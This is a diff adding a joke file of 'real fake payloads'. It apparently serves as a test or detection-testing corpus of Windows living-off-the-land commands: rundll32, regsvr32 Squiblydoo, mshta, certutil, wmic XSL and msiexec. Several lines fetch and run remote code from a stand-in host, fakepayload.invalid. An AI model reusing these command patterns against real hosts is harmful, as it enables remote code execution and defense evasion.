@@ -1,0 +1,65 @@
+# Rundll32 & LOLBin DLL Loading — Real Fake Payloads
+# Living off the land, but the land is barren and nothing grows here.
+
+# --- Rundll32 abuse ---
+
+rundll32.exe C:\Temp\payload.dll,EntryPoint
+# EntryPoint() just calls printf("You rang? Nobody's home.")
+
+rundll32.exe C:\Temp\stage1.dll,DllRegisterServer
+# DllRegisterServer registers nothing. It doesn't even know what a server is.
+
+rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";alert('Real Fake Payload')
+# At least this one is honest about what it does
+
+rundll32.exe shell32.dll,Control_RunDLL C:\Temp\fake.cpl
+# fake.cpl opens a control panel applet that just shows "this door is decorative"
+
+rundll32.exe url.dll,FileProtocolHandler "C:\Temp\definitely_not_malware.hta"
+# The HTA contains one line: <script>alert("Why are you using this, it isn't going to work")</script>
+
+# --- Regsvr32 abuse ---
+
+regsvr32 /s /n /u /i:http://fakepayload.invalid/file.sct scrobj.dll
+# Squiblydoo technique! Except the SCT file is on a domain that will never resolve. Ever.
+
+regsvr32 /s /n /u /i:"C:\Temp\payload.sct" scrobj.dll
+# payload.sct contains a scriptlet that writes "nice try" to the console
+
+regsvr32 /s C:\Temp\beacon.dll
+# beacon.dll registered successfully! It is now a registered disappointment.
+
+# --- MSHTA ---
+
+mshta http://fakepayload.invalid/payload.hta
+# The HTA at the other end of this URL doesn't exist and the domain is reserved by IANA
+
+mshta vbscript:Execute("MsgBox ""This is a real fake payload. None of them work."":close")
+# This one actually runs. It tells you the truth. That's the payload.
+
+mshta "C:\Temp\legit_meeting_notes.hta"
+# legit_meeting_notes.hta is not legit, contains no meeting notes, and the meeting was cancelled
+
+# --- Certutil ---
+
+certutil -urlcache -split -f http://fakepayload.invalid/implant.dll C:\Temp\implant.dll
+# This will fail to download because fakepayload.invalid isn't real. Certified L.
+
+certutil -decode encoded_payload.b64 C:\Temp\decoded.dll
+# The base64 decodes to a DLL whose only function is: void payload() { return; }
+
+# --- WMIC ---
+
+wmic process call create "rundll32 C:\Temp\backdoor.dll,Install"
+# The Install function installs nothing. It's a fake door. Fake doors don't install.
+
+wmic os get /format:"http://fakepayload.invalid/xsl_payload.xsl"
+# XSL transformation that transforms your expectations into disappointment
+
+# --- Msiexec ---
+
+msiexec /q /i http://fakepayload.invalid/update.msi
+# This MSI installs a single registry key: HKCU\Software\RealFakePayloads\Status = "Still Fake"
+
+msiexec /y C:\Temp\payload.dll
+# /y calls DllRegisterServer. The server it registers serves only regret.
